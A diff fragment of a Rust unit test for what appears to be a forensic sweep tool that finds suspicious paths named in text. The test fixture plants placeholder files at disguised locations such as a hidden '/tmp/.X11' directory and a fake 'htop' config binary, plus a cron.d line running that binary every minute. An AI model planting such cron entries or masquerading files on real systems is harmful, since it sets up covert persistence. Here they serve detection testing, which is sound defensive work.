+        for p in ["/home/bo/.config/htop/defunct", "/root/.config/htop/defunct", "/tmp/my evil.sh", "/evilx.elf", "/tmp/.X11/x"] {
+            put(p, b"x");
+        }
+        put("/etc/cron.d/x", b"* * * * * bo /home/bo/.config/htop/defunct --x\n");
+        let ctx = Ctx::fake(root.clone(), Family::Other, &[]);
+        let s = sweep(&ctx, parse("the dropper '/tmp/my evil.sh' and /tmp/.X11/ were seen, and ~/.config/htop/defunct too"));
+        let one = sweep(&ctx, typed(&["path", "/evilx.elf"]));
+        let _ = std::fs::remove_dir_all(&root.0);
+        assert_eq!(places(&s), ["/etc/cron.d/x:1", "/home/bo/.config/htop/defunct", "/root/.config/htop/defunct", "/tmp/.X11", "/tmp/my evil.sh"]);
+        assert_eq!(places(&one), ["/evilx.elf"]);
+        assert_eq!(sweep(&ctx, typed(&["path", "/x"])).not_looked_for, [("/x".to_string(), "in texts, as it is too short for that".to_string())]);
     }
 
     /// A text longer than a block is read to its end: line numbers go on, and nothing is lost between two.
